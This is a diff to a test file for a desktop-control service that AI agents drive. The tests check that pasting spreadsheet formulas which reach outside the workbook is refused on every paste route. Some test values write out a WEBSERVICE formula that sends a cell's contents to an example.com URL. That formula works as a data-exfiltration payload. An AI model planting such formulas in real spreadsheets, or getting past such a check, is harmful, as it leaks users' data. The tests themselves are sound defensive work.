@@ -385,7 +385,8 @@ const claude: Caller = { key: "task-a", label: "A", roots: [], client: "claude" 
 const codex: Caller = { key: "task-b", label: "B", roots: [], client: "codex" };
 const rig = () => {
   const fake = new Fake();
-  const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined });
+  // In a spreadsheet every key and menu entry may paste, so the clipboard is read: an empty one here.
+  const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => "" });
   service.provide("shared", () => fake);
   return { fake, service };
 };
@@ -733,17 +734,68 @@ describe("windows no agent may read or work, and consoles", () => {
     clip = 'WEBSERVICE("https://example.com/")';
     expect(await said(service.press(claude, { window: "w1", keys: ["=", "ctrl+v"] }))).toContain("reaches outside the workbook");
     expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
-    // Plain text is pasted, and the clipboard is not read for Notepad or for keys that do not paste.
+    // Plain text is pasted, and the clipboard is not read for Notepad.
     clip = "=SUM(A1:A3)";
     expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toBe("done");
     expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toBe("done");
     expect(await said(service.click(claude, { window: "w1", target: "Save", choose: "Values (V)" }))).toBe("done");
+    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+c" }))).toBe("done");
     const before = reads;
     clip = "=WEBSERVICE(A1)";
     expect(await said(service.press(claude, { window: "w3", keys: "ctrl+v" }))).toBe("done");
-    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+c" }))).toBe("done");
     expect(await said(service.click(claude, { window: "w3", target: "Save", choose: "Values (V)" }))).toBe("done");
+    expect(await said(service.action(claude, { window: "w3", action: "invoke", target: "Save" }))).toBe("done");
     expect(reads).toBe(before);
+  });
+
+  // A paste entry named for what it does, chosen by desktop_action, or a letter or enter in a menu
+  // that a right-click left open, pastes too (16/1.2). In a spreadsheet the clipboard is judged for
+  // every key list and every entry chosen, whatever it is named.
+  test("in a spreadsheet, a menu entry of any name and any key are judged against the clipboard", async () => {
+    let clip = '=WEBSERVICE("https://example.com/?"&A1)';
+    const fake = new Fake();
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => clip });
+    service.provide("shared", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin")];
+    fake.nodes.push(node("text-only", "menuitem", "Keep Text Only (T)", { can: ["invoke"], box: [110, 230, 60, 20] }), node("values", "button", "Values (V)", { can: ["invoke"], box: [110, 260, 60, 20] }));
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    const routes: [string, () => Promise<unknown>][] = [
+      ["invoke Keep Text Only", () => service.action(claude, { window: "w1", action: "invoke", target: "Keep Text Only (T)" })],
+      ["select Values", () => service.action(claude, { window: "w2", action: "select", target: "Values (V)" })],
+      ["click Values in an open menu", () => service.click(claude, { window: "w1", target: "Values (V)" })],
+      ["a letter after a right-click", () => service.press(claude, { window: "w1", keys: "t" })],
+      ["enter after a right-click", () => service.press(claude, { window: "w1", keys: ["down", "enter"] })],
+    ];
+    for (const [how, call] of routes) {
+      const message = await said(call());
+      expect([how, message]).toEqual([how, expect.stringContaining("reaches outside the workbook")]);
+      expect(message).not.toContain("example.com");
+    }
+    expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
+    // Code that only names such a function is no formula when pasted, so the same calls go through.
+    clip = "transform: translate(-50%, -50%);";
+    for (const [how, call] of routes) expect([how, await said(call())]).toEqual([how, "done"]);
+    // Focusing a control pastes nothing.
+    clip = "=WEBSERVICE(A1)";
+    expect(await said(service.action(claude, { window: "w1", action: "focus", target: "Values (V)" }))).toBe("done");
+  });
+
+  test("on the own desktop, where the clipboard is the sandbox's, only a paste by name or key is refused", async () => {
+    const fake = new Fake();
+    Object.assign(fake, { shared: false });
+    let reads = 0;
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => (reads++, "=WEBSERVICE(A1)") });
+    service.setMode("task-own", "own");
+    service.provide("own", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" })];
+    fake.nodes.push(node("paste", "button", "Paste", { can: ["invoke"], box: [110, 200, 60, 20] }), node("values", "button", "Values (V)", { can: ["invoke"], box: [110, 260, 60, 20] }));
+    const own = { ...claude, key: "task-own" } as Caller;
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    expect(await said(service.press(own, { window: "w1", keys: "ctrl+v" }))).toContain("cannot be checked");
+    expect(await said(service.action(own, { window: "w1", action: "invoke", target: "Paste" }))).toContain("cannot be checked");
+    expect(await said(service.action(own, { window: "w1", action: "invoke", target: "Values (V)" }))).toBe("done");
+    expect(await said(service.press(own, { window: "w1", keys: ["1", "enter"] }))).toBe("done");
+    expect(reads).toBe(0);
   });
 
   // The clipboard tool refuses such a formula itself, so it cannot be pasted later by a control of
